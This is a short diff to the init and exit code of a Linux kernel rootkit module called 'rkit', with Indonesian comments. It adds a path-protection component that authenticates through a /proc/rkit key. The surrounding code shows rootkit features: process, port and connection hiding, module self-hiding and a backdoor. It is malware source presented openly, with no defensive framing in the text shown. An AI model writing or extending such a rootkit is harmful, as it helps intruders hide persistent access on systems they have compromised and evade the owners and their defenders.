@@ -21,6 +21,10 @@
 #include "compat/kver.h"
 #include "rkit.h"
 
+/* protect_p.c (path-protect + auth via /proc/rkit "key <hex32>") */
+int  p6_init(void);
+void p6_exit(void);
+
 static char *hide;
 static char *hidepid;
 static char *hideport;      /* csv desimal: "8080,4444" */
@@ -270,6 +274,8 @@ static int __init rkit_init(void)
 		goto err_kill;
 
 	/* ---- fitur OPSIONAL: gagal = peringatan saja, load tetap jalan ---- */
+	if (p6_init())
+		pr_warn("rkit: protect path tidak aktif (kprobe gagal)\n");
 	if (rk_seq_init())
 		pr_warn("rkit: conn-hide tidak aktif (kretprobe seq_show gagal)\n");
 	if (rk_modhide_init())
@@ -293,6 +299,7 @@ static void __exit rkit_exit(void)
 {
 	if (rk_modhide_active())
 		rk_modhide_show();   /* pastikan terdaftar lagi sebelum keluar */
+	p6_exit();
 	rk_backdoor_exit();
 	rk_seq_exit();
 	rk_ctl_exit();
